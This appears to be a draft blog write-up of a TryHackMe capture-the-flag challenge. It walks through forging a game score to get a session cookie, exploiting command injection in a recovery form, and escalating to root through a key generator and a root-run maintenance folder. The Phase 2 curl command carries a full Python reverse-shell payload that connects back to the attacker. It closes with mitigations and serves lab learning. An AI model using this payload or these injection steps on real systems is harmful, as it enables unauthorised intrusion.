@@ -1,0 +1,264 @@
+---
+title: "Advent of Cyber 2026 SQ1: The Unwinnable Game"
+description: "Take back the town's files, work your way onto the machine behind the portal, and find out who's really running it."
+date: "2026-12-08"
+categories: [TryHackMe, Advent of Cyber, Write-Up]
+draft: true
+---
+
+## Executive Summary & Attack Chain
+This challenge starts with a "rigged" browser game and recovery portal where standard play and guessing lead nowhere. Starting from an unwinnable front-end, we inspect client-side JavaScript to unlock session access and exploit unsanitized command concatenation in an API endpoint to gain working-user access. We then pivot to a privileged user through a deterministic key generator and verify root execution via a watched maintenance directory, achieving full machine control.
+
+> **Chain:** `Initial Discovery` -> `Foothold` -> `Privilege Escalation`
+
+Challenge link: [TryHackme AoC 2026 Sidequests](https://tryhackme.com/room/sq1-the-unwinnable-game-se4d)
+
+---
+
+## Phase 1: Enumeration & Discovery
+
+### OODA
+**Observe**: We know there's a game that no one is able to win. Therein lies a hint to solving the challenge: we aren't supposed to play in the regular sense. And yet there is a way to win. 
+
+**Orientate**: A single website, no subdirectories except /vault. Navigating to that page manually just returns us back to where we started. 
+
+**Decide**: We aren't meant to play fair, so how can we find out what's possible? How can we find out more about the game? What does it reveal about itself? How can we win without playing? ("Wargames", anyone?)? How can we get to /vault?
+
+**Act**:
+- figure out how the game functions as an initial baseline. See if it really is "out" to win
+- See what's under the hood of the website. Find baseline what makes it tick, and hopefully uncover what "win" means.
+
+Let's run an nmap scan to be sure there's no other services running, and that we find the right port for the target. Since we don't know the port, we'll cast a wide net with `-p 0-65535`. This scans every port in the range, at the given IP. It might take some time.
+
+![Nmap scan](images/nmap-scan-redacted.png)
+
+Once the scan is complete, we see an interesting open tcp port. Good, that's our target. Let's take a look at that game.
+
+## Phase 2: Initial Access
+
+**Initial baseline game function**
+
+Using the browser to load the website at http://REDACTED\_IP:REDACTED\_PORT, we are greeted with:
+
+![Main page](images/website.png)
+
+Test out the game. Try as you might, there's no way to win. Kirk would feel right at home here. We can conclude there's another mode by which we can win this, or as the first flag hints at, claim the prize the game always promised.
+
+Let's take a look at the source code of the site to get a better idea of how it works, and if there's anything we can leverage.
+View the page source in your favorite browser, and scroll to the bottom. We see 2 JS files:
+
+```html
+<script src="/static/sha256.js"></script>
+<script src="/static/game.js"></script>
+```
+
+Lovely. Take a look inside each one, again, to see what they do, how they might be involved, and if there is anything we can leverage.
+
+`sha256.js` looks like it implements a custom hashing algorithm. We don't know what to do with that yet. 
+
+`game.js` looks more promising. Starting at the top of the file, we see a hard-coded secret 'key'. Hard-coded secrets are a vulnerability waiting to be exploited. The rest of the file takes care of running the game. The most interesting function is near the middle, called `submitScore`. Take a closer look at the function:
+
+- it calls `hmacSha256Hex(SCORE_SECRET, String(finalScore))`, passing in the hard-coded secret from above, and a score. Where did we see a hashing function with that signature?
+- it calls an API at /api/score. Can we do the same?
+- it POSTs to the API, passing JSON data, and the body includes the final score that was also used in the hashing function, and finally, the result of said function.
+- it redirects to `/vault` when `data.won` has a value that evaluates to true.
+
+Now we know where we are headed: `/vault`. To get there, we need to find the score that produces the correct `sig` value when passed to `hmacSha256Hex` along with `SCORE_SECRET`. The hint on how to proceed is in the secret itself. Let's play along.
+
+Back to the browser and on the initial website, try to navigate to `/vault` by  appending to the end of the URL. Notice what happens; no can do. We need a way to get to `/vault` that the site recognizes as valid. 
+
+Open up Dev Tools. In Dev Tools, click on the Network tab, and hit 'Reload'. This will pull down all the files associated with the site. We now have access to the JS files. 
+
+Click on the 'Console' tab. Let's make sure we can see the files. At the console prompt, type:
+`typeof SCORE_SECRET`
+and press Enter. You should see `"string"` in the output. Good. Now, let's call that function.
+
+
+```
+hmacSha256Hex(<SCORE_SECRET>, String(1));
+
+```
+
+We are calling the function, passing it the actual value of SCORE_SECRET, and a small number to test the behavior. When you hit Enter, you should see the resulting hash of the inputs. Excellent. that is the `sig`, or the hash that is passed to the endpoint. 
+
+But wait, we need the score that hashes to a value that makes `data.won` evaluate to true.
+Remember what the secret said? 
+
+The easiest way to run through the possibilities is on the command line. Use cURL to send the exact same request that we saw in the `submitScore` function:
+
+```bash
+$ curl -i -X POST http://<TARGET_IP>:31337/api/score \
+-H "Content-Type: application/json" \
+-d '{"score": <score>, "sig": <hash value>
+}'
+```
+
+To summarize this step:
+
+- use the custom hash function in the browser with various scores to get their hashes.
+- take the hash and the score, put them into cURL as shown above, using your target IP and port, and the score and hash you found.
+
+Once we have found the right score that produces the right hash, we are given a way to access the vault:
+
+```bash
+HTTP/1.1 200 OK
+Server: Werkzeug/3.1.9 Python/3.12.3
+Date: [REDACTED_DATE]
+Content-Type: application/json
+Content-Length: 69
+Vary: Cookie
+Set-Cookie: session=eyJ3b24iOnRydWV9.ax9mTQ.LPdB6igVgAbd8mFY3rPhil2QCqA; HttpOnly; Path=/
+Connection: close
+
+{"message":"That's... not supposed to happen.","ok":true,"won":true}
+
+```		
+We see that `"won":true`. Great. And we also get a treat; a cookie. That's our way to the vault.
+
+Let's issue a second cURL command, this time using the cookie we just received, and the `/vault` endpoint:
+
+```bash
+$ curl -i -X GET http://<TARGET_IP>:31337/vault \
+  -b "session=<YOUR_SESSION_COOKIE>" \
+
+```
+Or, you can manually enter the session cookie through Dev Tools, and navigate to the /vault URL:
+
+![Vault entrance and first flag](images/vault-&-first-flag-redacted.png)
+
+Great, the vault opens, and the first flag is won! 
+
+We now see some instructions and a web form. It looks like we're meant to put some text in the field, a 'household' it says, and the data held ransom for that household will be released. We also see an example, 'creekside_inn'. Let's try that, see what happens:
+
+![Form test](images/form-output.png)
+
+Notice the format of the output. Is that really a downloadable file? It looks like plain text output, where the form input is passed directly to the back-end script without sanitization. Let's test it out:
+
+![Garbage input to test behavior](images/garbage-in.png)
+
+Yes, we can basically put in whatever we want. 
+
+Let's take a step back.... it's asking for household names. Do we know any, related to this challenge? Do we want to guess? Remember one of the guidelines from the intro: If you are spraying passwords and guessing, you've gotten off-track. 
+OK, that's not the way. What else do we know.... What did we discover with the game? It isn't meant to be won the way it is written. Maybe the same applies here. 
+
+If we can put anything we want, maybe we can get the system to tell us about itself, and we can better determine the next move. Let's try:
+
+![Cmd injection into web form](images/cmd-injection-id.png)
+
+Oh, look at that: a user on what appears to be a linux-based system. We now know command injection is the play here. Let's move back over to command line. We set up a listener with netcat,  then use cURL to inject a reverse shell.
+
+In a new terminal window, run:
+
+```bash
+nc -lvnp YOUR_PORT
+```
+choose whatever port you want for the listener to listen for connections on. Use the same port in the cURL to set up the reverse shell. In a different terminal window from the listener, run:
+
+```bash
+$ curl -i -X POST http://TARGET_IP:PORT/api/recover \
+  -b "session=YOUR_SESSION_COOKIE" \
+  -H "Content-Type: application/x-www-form-urlencoded" \
+  --data-urlencode 'household=creekside_inn;python3 -c '\''import socket,subprocess,os;s=socket.socket();s.connect(("YOUR_VPN_IP",YOUR_PORT));[os.dup2(s.fileno(),fd) for fd in (0,1,2)];subprocess.call(["/bin/sh","-i"])'\''' 
+```
+
+You should now see a new prompt in the terminal running the netcat listener. Let's improve the user experience a bit and run:
+
+```bash
+└─$ nc -lvnp 8888          
+listening on [any] 8888 ...
+connect to [REDACTED_IP] from (UNKNOWN) [REDACTED_IP] 45200
+/bin/sh: 0: can't access tty; job control turned off
+$ python3 -c 'import pty; pty.spawn("/bin/bash")'
+relay@tryhackme-2404:~/relay-app$ 
+```
+We learned from the nmap scan that this is a python-based website, so we know python is installed, which makes that command line a reasonable choice.
+
+And we're in.
+
+
+## Phase 3: Lateral Movement & Privilege Escalation
+
+
+The context has changed. Let's run through the OODA loop once again.
+
+**Observe**: The prompt shows the user we now logged in as (relay) along with the host. We can also see we are in /home/relay/relay-app
+
+**Orientate**: See above. We can go to /home for a higher view. Ultimately, we are looking to escalate to root, or run commands as root. 
+
+**Decide**:
+
+- We need to see this user's permissions and breadth of access
+- We are looking for any files that might contain the flag, keeping an eye out for hints, or the next logical step to take
+
+**Act**:
+
+1. see what resides in /home
+2. determine user's permissions
+3. see if there are any other users we can access.
+
+```bash
+relay@tryhackme-2404:~/relay-app$ cd ..;ls
+relay-app  user.txt  venv
+```
+
+Perfect. `user.txt` holds the second flag.
+
+Going even further up the directory tree:
+
+```bash
+relay@tryhackme-2404:/$ cd home
+relay@tryhackme-2404:/home$ ls
+operator  relay  ubuntu
+```
+
+We see another user, 'operator'. Let's find a way to see what they have for us to use.
+
+Navigate back to /home/relay/relay-app, and run `cat app.py`. Anything interesting jump out? That's right, a path to the script that runs in the background of the /api/recover endpoint. That's our next visit.
+
+Navigating to that directory, we see a clearly marked text file - third flag!
+
+Take a look at the other files, especially the one that looks like it generates keys for a certain user. Can we take advantage? Yes. Run it to get a new key. Use the new key to `su` into the user the key belongs to. First escalation done.
+
+Go to the new user's home dir, and find a nice gift: fourth flag! Almost done. 
+
+Read the README file, and understand the process it outlines. The user we are currently operating as does not have sudo permissions because... reasons, but it sounds like there is a folder nearby that will run as root, any file placed into it. Sound familiar? A variant of command injection, but this time through a file. 
+
+Test the theory with a simple script:
+
+```bash
+printf '#!/bin/bash\nid > /tmp/runner_check.txt\n' > /home/operator/maintenance/test_check.sh
+```
+
+This bash line will write the output of `id` to `/tmp/runner_check.txt`; the entire cmd is written to a file inside the auto-run folder. Opening our test file we see indeed the id and confirm execution as root.
+
+Now, we need to craft a command line that will output the contents of /home/root and the output of any interesting files. Using the same process as above, we do:
+
+```bash
+printf '#!/bin/bash\nls /root > /tmp/runner_check.txt\n' > /home/operator/maintenance/test_check.sh
+```
+
+And check the output to make sure there is something there worth reading. And of course, there is. Adjust the command line to `cat` out the file:
+
+
+```bash
+printf '#!/bin/bash\ncat /root/<FILENAME> > /tmp/runner_check.txt\n' > /home/operator/maintenance/test_check.sh
+```
+
+Fifth and final flag! Success and well done.
+
+---
+
+## Learning Log & Takeaways
+* **New Concept/Tool Learned:**
+  *  Command injection
+  *  using cURL to access websites, passing cookies and using various request data formats
+  *  Reverse shell creation and deployment
+* **Mistake to Avoid Next Time:**
+  * Try not to get lost in the weeds. That's why we run the OODA loop.
+* **Mitigation / Blue Team Fix:**
+
+  - Avoid executing user-supplied scripts as root: Replace arbitrary script execution in watched directories with explicit, allowlisted commands or tightly scoped services that follow least privilege.
+
+  - Eliminate shell injection (shell=True): Pass argument lists (subprocess.run([...], shell=False)) and strictly validate/allowlist inputs instead of concatenating strings into a shell command.
+
+  - Avoid deterministic credential derivation: Generate cryptographically random secrets per deployment and store them in restricted files/secret stores rather than hashing a hostname with a static salt in source code.
